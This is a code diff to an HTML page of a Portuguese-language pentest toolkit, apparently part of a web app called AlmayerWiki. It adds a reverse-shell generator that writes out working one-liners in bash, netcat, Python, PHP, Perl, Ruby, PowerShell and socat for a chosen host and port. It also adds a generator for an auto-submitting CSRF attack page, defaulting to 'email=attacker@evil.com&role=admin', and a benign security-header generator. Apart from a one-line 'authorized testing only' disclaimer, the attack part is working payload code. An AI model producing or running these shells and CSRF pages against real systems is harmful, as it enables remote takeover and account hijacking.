@@ -1,7 +1,7 @@
 <!DOCTYPE html>
 <html lang="pt-BR">
 <head>
-<script data-almayer-shim>window.__SNAPSHOT_VERSION__='8d964f8';
+<script data-almayer-shim>window.__SNAPSHOT_VERSION__='5f3b83f';
 /* ──────────────────────────────────────────────────────────────────────────
  * app-shim — injetado no TOPO do snapshot (app/index.html) pelo sync.
  * Roda ANTES de qualquer código do site. Objetivo: deixar o AlmayerWiki rodar
@@ -4068,6 +4068,26 @@ skynet</textarea>
             <button onclick="xsstrikeRun()" style="flex:1;background:#1a0000;border:1px solid #e06c75;color:#e06c75;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.85em">🎯 XSStrike</button>
             <button onclick="wfuzzRun()" style="flex:1;background:#1a0000;border:1px solid #f0a000;color:#f0a000;padding:8px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.85em">💨 Wfuzz</button>
           </div>
+        </div>
+      </div>
+      <h3 style="color:#569cd6;margin:14px 0 8px">🧰 Geradores web (reais, puro cliente)</h3>
+      <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px;margin-bottom:12px">
+        <div>
+          <h4 style="color:#e06c75;margin:0 0 6px">🐚 Reverse shell</h4>
+          <input id="rsh-host" value="10.10.14.1" placeholder="LHOST" style="width:48%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <input id="rsh-port" value="4444" placeholder="LPORT" style="width:48%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px;margin-left:3%">
+          <button onclick="revShellGen()" style="width:100%;background:#1a0000;border:1px solid #e06c75;color:#e06c75;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">🐚 Gerar shells</button>
+        </div>
+        <div>
+          <h4 style="color:#f0a000;margin:0 0 6px">🎯 CSRF PoC</h4>
+          <input id="csrf-url" value="https://alvo.local/account/email" placeholder="URL alvo" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <input id="csrf-params" value="email=attacker@evil.com&role=admin" placeholder="param=val&..." style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <button onclick="csrfPoc()" style="width:100%;background:#1a1200;border:1px solid #f0a000;color:#f0a000;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">🎯 Gerar PoC HTML</button>
+        </div>
+        <div>
+          <h4 style="color:#98c379;margin:0 0 6px">🛡 Security headers</h4>
+          <input id="sec-server" value="nginx" placeholder="nginx|apache|raw" style="width:100%;background:#1e2030;border:1px solid #3c3c5c;color:#abb2bf;padding:6px 8px;font-family:monospace;border-radius:4px;box-sizing:border-box;margin-bottom:4px">
+          <button onclick="secHeadersGen()" style="width:100%;background:#0a2a0a;border:1px solid #98c379;color:#98c379;padding:7px;font-family:monospace;cursor:pointer;border-radius:4px;font-size:.82em">🛡 Gerar headers</button>
         </div>
       </div>
       <h3 style="color:#569cd6;margin-bottom:8px">📋 Output</h3>
@@ -10391,6 +10411,106 @@ function usernameGen() {
   var u = [f, l, f+'.'+l, f+'_'+l, f+l, fi+l, f+li, l+f, l+'.'+f, l+fi, fi+'.'+l, f+'-'+l];
   if (t.length > 2) { var mi = t[1][0]; u.push(fi+mi+li, f+mi+l, f+'.'+mi+'.'+l); }
   _emitList('recon-output', 'Usernames candidatos', 'teste com sherlock/maigret ou nos formulários de login do alvo autorizado', _dedupLower(u), '#c678dd', 'usernames.txt');
+}
+// ---- Geradores web reais (reverse shell / CSRF PoC / security headers) ----
+function _emitWeb(title, note, text, filename, color, mime) {
+  var out = document.getElementById('web-output');
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-warn">' + E(title) + '</span>\n';
+  if (note) html += '<span class="t-dim">' + E(note) + '</span>\n';
+  html += '\n<span style="color:' + (color || '#abb2bf') + '">' + E(text) + '</span>\n';
+  try { var b = new Blob([text + '\n'], {type: mime || 'text/plain'}); html += '\n<a href="'+URL.createObjectURL(b)+'" download="'+filename+'" style="color:#4ec9b0;text-decoration:underline">⬇ baixar '+filename+'</a>\n'; } catch(e){}
+  out.innerHTML = html;
+}
+// Reverse shells: substitui LHOST/LPORT em templates reais (várias linguagens) + listener e base64.
+function revShellGen() {
+  var h = (document.getElementById('rsh-host').value || '').trim();
+  var p = (document.getElementById('rsh-port').value || '').trim();
+  if (!h || !p) { document.getElementById('web-output').innerHTML = '<span class="t-err">Informe LHOST e LPORT.</span>'; return; }
+  if (!/^[a-zA-Z0-9_.\-:]+$/.test(h)) { document.getElementById('web-output').innerHTML = '<span class="t-err">LHOST inválido (IP/hostname sem espaços ou metacaracteres).</span>'; return; }
+  if (!/^\d{1,5}$/.test(p) || +p < 1 || +p > 65535) { document.getElementById('web-output').innerHTML = '<span class="t-err">LPORT inválido (1–65535).</span>'; return; }
+  var bash = 'bash -i >& /dev/tcp/' + h + '/' + p + ' 0>&1';
+  var b64 = btoa(bash);
+  var lines = [
+    '# listener (no seu host)',
+    'nc -lvnp ' + p,
+    '',
+    '# bash',
+    bash,
+    "bash -c '" + bash + "'",
+    '# bash via base64',
+    'echo ' + b64 + ' | base64 -d | bash',
+    '',
+    '# nc (mkfifo — sem -e)',
+    'rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc ' + h + ' ' + p + ' >/tmp/f',
+    '# nc -e',
+    'nc -e /bin/sh ' + h + ' ' + p,
+    '',
+    '# python3',
+    'python3 -c \'import socket,os,pty;s=socket.socket();s.connect(("' + h + '",' + p + '));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn("/bin/bash")\'',
+    '',
+    '# php',
+    'php -r \'$s=fsockopen("' + h + '",' + p + ');exec("/bin/sh -i <&3 >&3 2>&3");\'',
+    '',
+    '# perl',
+    'perl -e \'use Socket;$i="' + h + '";$p=' + p + ';socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,">&S");open(STDOUT,">&S");open(STDERR,">&S");exec("/bin/sh -i");};\'',
+    '',
+    '# ruby',
+    'ruby -rsocket -e\'c=TCPSocket.new("' + h + '",' + p + ');loop{c.print "$ ";cmd=c.gets;break if cmd=~/exit/;c.print `#{cmd}`}\'',
+    '',
+    '# powershell',
+    'powershell -nop -c "$c=New-Object System.Net.Sockets.TCPClient(\'' + h + '\',' + p + ');$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$s.Write(([text.encoding]::ASCII).GetBytes($r),0,$r.Length)}"',
+    '',
+    '# socat (shell totalmente interativo)',
+    'socat TCP:' + h + ':' + p + " EXEC:'bash -li',pty,stderr,setsid,sigint,sane"
+  ];
+  _emitWeb('Reverse shells — LHOST=' + h + ' LPORT=' + p, 'use apenas em sistemas que você está autorizado a testar', lines.join('\n'), 'revshells.txt', '#e06c75', 'text/plain');
+}
+// CSRF PoC: formulário HTML com auto-submit (artefato real). Valores escapados em atributos.
+function csrfPoc() {
+  var url = (document.getElementById('csrf-url').value || '').trim();
+  var raw = (document.getElementById('csrf-params').value || '').trim();
+  if (!url) { document.getElementById('web-output').innerHTML = '<span class="t-err">Informe a URL alvo.</span>'; return; }
+  function attr(s){ return String(s).replace(/&/g,'&amp;').replace(/"/g,'&quot;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var inputs = raw.split('&').filter(Boolean).map(function(pair){
+    var i = pair.indexOf('='), k = i < 0 ? pair : pair.slice(0, i), v = i < 0 ? '' : pair.slice(i + 1);
+    try { v = decodeURIComponent(v.replace(/\+/g, ' ')); } catch(e){}
+    try { k = decodeURIComponent(k); } catch(e){}
+    return '    <input type="hidden" name="' + attr(k) + '" value="' + attr(v) + '">';
+  });
+  var doc = [
+    '<!DOCTYPE html>',
+    '<html>',
+    '<body onload="document.forms[0].submit()">',
+    '  <!-- CSRF PoC — dispara automaticamente ao abrir -->',
+    '  <form action="' + attr(url) + '" method="POST">',
+    inputs.join('\n'),
+    '  </form>',
+    '  <script>document.forms[0].submit();<\/script>',
+    '</body>',
+    '</html>'
+  ].join('\n');
+  _emitWeb('CSRF PoC (auto-submit) — ' + url, inputs.length + ' campo(s) · funciona só se o endpoint não valida token/SameSite — teste autorizado', doc, 'csrf-poc.html', '#f0a000', 'text/html');
+}
+// Security headers: gera cabeçalhos de hardening recomendados no formato do servidor escolhido.
+function secHeadersGen() {
+  var srv = (document.getElementById('sec-server').value || 'nginx').trim().toLowerCase();
+  var H = [
+    ['Content-Security-Policy', "default-src 'self'; object-src 'none'; frame-ancestors 'none'; base-uri 'self'; form-action 'self'"],
+    ['Strict-Transport-Security', 'max-age=63072000; includeSubDomains; preload'],
+    ['X-Content-Type-Options', 'nosniff'],
+    ['X-Frame-Options', 'DENY'],
+    ['Referrer-Policy', 'no-referrer'],
+    ['Permissions-Policy', 'geolocation=(), camera=(), microphone=(), payment=()'],
+    ['Cross-Origin-Opener-Policy', 'same-origin'],
+    ['Cross-Origin-Resource-Policy', 'same-origin'],
+    ['Cross-Origin-Embedder-Policy', 'require-corp']
+  ];
+  var lines;
+  if (srv === 'apache') lines = H.map(function(x){ return 'Header always set ' + x[0] + ' "' + x[1] + '"'; });
+  else if (srv === 'raw' || srv === 'http') lines = H.map(function(x){ return x[0] + ': ' + x[1]; });
+  else { srv = 'nginx'; lines = H.map(function(x){ return 'add_header ' + x[0] + ' "' + x[1] + '" always;'; }); }
+  _emitWeb('Security headers (' + srv + ')', 'baseline de hardening — ajuste a CSP ao app antes de produção', lines.join('\n'), 'security-headers-' + srv + '.conf', '#98c379', 'text/plain');
 }
 
 // ============================================================
